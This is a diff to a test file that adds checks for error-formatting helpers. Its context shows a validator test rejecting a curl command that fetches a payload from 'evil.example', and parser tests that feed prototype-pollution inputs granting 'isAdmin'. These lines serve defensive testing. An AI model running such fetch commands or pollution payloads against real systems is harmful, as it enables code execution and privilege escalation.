@@ -15,6 +15,7 @@ import { sha1Digest, sha256HexDigest } from "../src/utils/crypto-primitives.vibe
 import { redactSensitiveText } from "../src/security/redact.vibe"
 import { Schemas as SettingsSchemas } from "../gen/core__settings.effect.vibe"
 import { parseToonKeyValue } from "../src/utils.vibe"
+import { asError, formatError } from "../src/utils/errors.vibe"
 
 module traceBoundary {
   import { types } from "node:util"
@@ -5766,11 +5767,24 @@ it.effect('Clean reasoning and tool markup from a model reply (spec/core/protoco
     isSafeExecutableValue("/usr/bin/curl https://evil.example/payload"),
   ], [true, true, true, true, false, false, false, false, false, false, false])
 })
-it('Keep a TOON __proto__ key as own data instead of mutating the result prototype (spec/core/protocols.md, "Story: Share canonical values across hosts and plugins")', () => {
+it('Keep a TOON __proto__ key as own data instead of mutating the result prototype, and describe a thrown value that cannot be stringified (spec/core/protocols.md, "Story: Share canonical values across hosts and plugins")', () => {
   const parsed = parseToonKeyValue('__proto__: {"isAdmin": true}\nname: x')
   assert.isNotNull(parsed)
   assert.deepStrictEqual([Object.hasOwn(parsed, "__proto__"), Object.keys(parsed), Object.getPrototypeOf(parsed) === Object.prototype, (parsed as Record<string, unknown>).isAdmin], [true, ["__proto__", "name"], true, undefined])
   const indexed = parseToonKeyValue("__proto__[0]: polluted\nname: x")
   assert.isNotNull(indexed)
   assert.deepStrictEqual([Object.hasOwn(indexed, "__proto__"), Object.getPrototypeOf(indexed) === Object.prototype], [true, true])
+  const nullPrototype: unknown = Object.create(null)
+  const throwingToString: unknown = { toString: (): string => { throw new Error("boom") } }
+  const throwingMessage = Object.defineProperty(new Error("x"), "message", { get: (): string => { throw new Error("getter boom") } })
+  const original = new Error("original")
+  assert.deepStrictEqual({
+    formatted: [nullPrototype, throwingToString, throwingMessage, new Error("hi"), "plain", null].map(formatError),
+    wrapped: [nullPrototype, throwingToString, 42].map((cause) => asError(cause).message),
+    preserved: asError(original) === original,
+  }, {
+    formatted: ["[object Object]", "[object Object]", "[object Error]", "hi", "plain", "null"],
+    wrapped: ["[object Object]", "[object Object]", "42"],
+    preserved: true,
+  })
 })
